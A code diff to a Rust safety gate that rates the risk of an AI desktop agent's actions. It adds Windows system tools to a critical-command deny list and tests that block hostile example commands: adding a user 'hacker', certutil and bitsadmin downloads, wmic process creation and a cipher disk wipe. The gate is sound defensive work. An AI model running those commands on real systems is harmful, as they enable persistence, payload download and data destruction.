@@ -159,7 +159,7 @@ fn classify_risk(cmd: &ActionCommand) -> (RiskTier, String) {
             (RiskTier::Tier1Low, format!("Focus window: {title}"))
         }
         ActionCommand::CloseWindow { title } => {
-            (RiskTier::Tier1Low, format!("Close window: {title}"))
+            (RiskTier::Tier2High, format!("Close window: {title}"))
         }
         ActionCommand::OpenUrl { url } => {
             let lower = url.to_ascii_lowercase();
@@ -174,13 +174,8 @@ fn classify_risk(cmd: &ActionCommand) -> (RiskTier, String) {
         }
         ActionCommand::LaunchApp { target } => {
             let lower = target.to_ascii_lowercase();
-            let base = lower
-                .rsplit(['\\', '/'])
-                .next()
-                .unwrap_or(&lower)
-                .strip_suffix(".exe")
-                .unwrap_or(&lower)
-                .trim();
+            let file_name = lower.rsplit(['\\', '/']).next().unwrap_or(&lower).trim();
+            let base = file_name.strip_suffix(".exe").unwrap_or(file_name).trim();
             if lower.contains("powershell")
                 || lower.contains("pwsh")
                 || base == "cmd"
@@ -236,7 +231,6 @@ fn classify_risk(cmd: &ActionCommand) -> (RiskTier, String) {
                     format!("Open Windows Settings: {target}"),
                 );
             }
-            let base = lower.strip_suffix(".exe").unwrap_or(&lower).trim();
             if safe_apps.contains(&base) {
                 return (RiskTier::Tier1Low, format!("Launch app: {target}"));
             }
@@ -268,6 +262,13 @@ fn classify_risk(cmd: &ActionCommand) -> (RiskTier, String) {
                 "-enc",
                 "reg ",
                 "format-",
+                "net ",
+                "sc ",
+                "schtasks",
+                "certutil",
+                "bitsadmin",
+                "wmic",
+                "cipher",
             ];
             if critical_tokens.iter().any(|tok| lower.contains(tok)) {
                 (
@@ -456,6 +457,81 @@ mod tests {
             assert_eq!(
                 gate.evaluate_with_permission(AgentMode::Drive, PermissionMode::Turbo, &launch),
                 SafetyDecision::Allow
+            );
+        }
+    }
+
+    #[test]
+    fn close_window_is_tier2_high() {
+        let gate = SafetyGate;
+        let close = ActionCommand::CloseWindow {
+            title: "Notepad".into(),
+        };
+        assert!(matches!(
+            gate.evaluate_with_permission(AgentMode::Drive, PermissionMode::RequestReview, &close),
+            SafetyDecision::RequireConfirm {
+                tier: RiskTier::Tier2High,
+                ..
+            }
+        ));
+        assert_eq!(
+            gate.evaluate_with_permission(AgentMode::Drive, PermissionMode::Auto, &close),
+            SafetyDecision::Allow
+        );
+    }
+
+    #[test]
+    fn launch_app_uses_basename_without_shadowing() {
+        let gate = SafetyGate;
+        assert_eq!(
+            gate.evaluate(
+                AgentMode::Drive,
+                &ActionCommand::LaunchApp {
+                    target: r"C:\Windows\notepad.exe".into(),
+                }
+            ),
+            SafetyDecision::Allow
+        );
+        assert!(matches!(
+            gate.evaluate(
+                AgentMode::Drive,
+                &ActionCommand::LaunchApp {
+                    target: r"C:\Windows\System32\cmd".into(),
+                }
+            ),
+            SafetyDecision::RequireConfirm {
+                tier: RiskTier::Tier3Critical,
+                ..
+            }
+        ));
+    }
+
+    #[test]
+    fn powershell_blocks_lolbins_as_tier3_critical() {
+        let gate = SafetyGate;
+        for script in [
+            "net user hacker /add",
+            "sc delete MyService",
+            "schtasks /create /tn Test",
+            "certutil -urlcache -split http://example.com",
+            "bitsadmin /transfer job http://example.com C:\\tmp\\a",
+            "wmic process call create cmd.exe",
+            "cipher /w:C:\\",
+        ] {
+            assert!(
+                matches!(
+                    gate.evaluate(
+                        AgentMode::Drive,
+                        &ActionCommand::RunPowershellSafe {
+                            script: script.into()
+                        }
+                    ),
+                    SafetyDecision::RequireConfirm {
+                        tier: RiskTier::Tier3Critical,
+                        ..
+                    }
+                ),
+                "expected Tier3Critical for `{script}`"
             );
         }
     }
